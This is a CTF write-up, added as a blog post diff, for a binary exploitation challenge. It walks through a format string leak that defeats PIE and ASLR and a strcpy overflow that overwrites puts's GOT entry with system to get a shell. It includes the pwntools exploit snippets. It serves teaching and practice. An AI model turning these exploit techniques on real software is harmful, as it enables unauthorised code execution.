@@ -1,0 +1,97 @@
+---
+title: 'NASCON - INTRO2'
+date: '2026-02-18'
+tags: ['pwn', 'binary exploitation', 'ctf', 'format string', 'GOT', 'NASCON']
+draft: false
+images: []
+summary: 'part 2 of the NASCON intro series , a format string leak kills PIE and ASLR , then a strcpy overflow lets me swap puts for system in the GOT'
+authors: ['default']
+---
+
+## Solution
+
+this is the follow up to [INTRO](/blog/nascon-intro) . same format string flavour but this time i
+added a second bug so people cant just one shot it with the free hook . lets read the code
+
+```c
+int convert_age(char* c){
+    char tmp[8];
+    strcpy(tmp , c);      // <--- strcpy into an 8 byte buffer , overflow
+    int age = atoi(tmp);
+    return age;
+}
+
+int main(){
+    char name[20];
+    char city[20];
+    char tmp [20];
+    scanf("%20s" , name);
+    printf(name);            // <--- format string
+    scanf("%20s" , city);
+    printf("\nFrom : %s\n" , city);
+    scanf("%20s" , tmp);
+    int age = convert_age(tmp);   // tmp is 20 bytes , goes into char[8] ...
+    char desc[50];
+    scanf("%50s" , desc);
+    puts(desc);              // <--- our final trigger
+}
+```
+
+so two things to notice here :
+
+- printf(name) is a format string bug again , thats our read primitive
+- convert_age does a strcpy of a 20 byte input into an 8 byte tmp . thats a clean stack overflow ,
+  thats our control primitive
+- and the last call is puts(desc) , which is the function i wanna turn into system
+
+the binary is PIE this time , so before i can overwrite anything i need to know where stuff actually
+is . thats what the format string is for .
+
+### leaking both bases
+
+one format string , two leaks . i grabbed a libc pointer and a binary pointer in the same shot
+
+```python
+payload = b'%28$p|%29$p|'
+io.sendlineafter(b': ' , payload)
+```
+
+index 28 landed on a libc address and index 29 landed on main (the binary) . the | are just
+separators so i can split the two values cleanly . from there the math is easy , subtract the known
+symbol offset from each leak to recover the bases , and then compute system and the real address of
+the puts GOT slot
+
+```python
+libc_base   = libc_leak   - libc.symbols['_IO_2_1_stdin_']
+system      = libc_base   + libc.symbols['system']
+binary_base = binary_leak - elf.symbols['main']
+puts_got    = binary_base + elf.got['puts'] + 0x98
+```
+
+now PIE and ASLR are both dead , we know where everything lives .
+
+### overflow -> overwrite puts in the GOT -> system
+
+this is where the convert_age overflow comes in . a strcpy into an 8 byte buffer with way more than 8
+bytes lets me reach past the buffer and set up the write that points puts's GOT entry at system . the
+city input is just filler to keep the flow going
+
+```python
+io.sendlineafter(b': ' , b'KalaShaKaku')           # city , dont care
+io.sendlineafter(b'age : ' , b'A'*12 + p64(puts_got))
+io.sendlineafter(b': ' , b'/bin/sh;' + p64(system))
+```
+
+### the trigger
+
+the last line of main is puts(desc) . but by now the puts GOT entry doesnt point to puts anymore , it
+points to system . and desc starts with /bin/sh; . so that innocent looking puts(desc) is really
+system("/bin/sh;...") and baam , shell .
+
+```text
+flag : NASCON{r4nd0m_wr1t3up_fl4g_n0t_r34l_x7q2}
+```
+
+---
+
+**Challenge files and exploit** are up on my pwn repo here → [pwn / nascon/intro2](https://github.com/HammadAhmedCheema/pwn/tree/main/nascon/intro2)
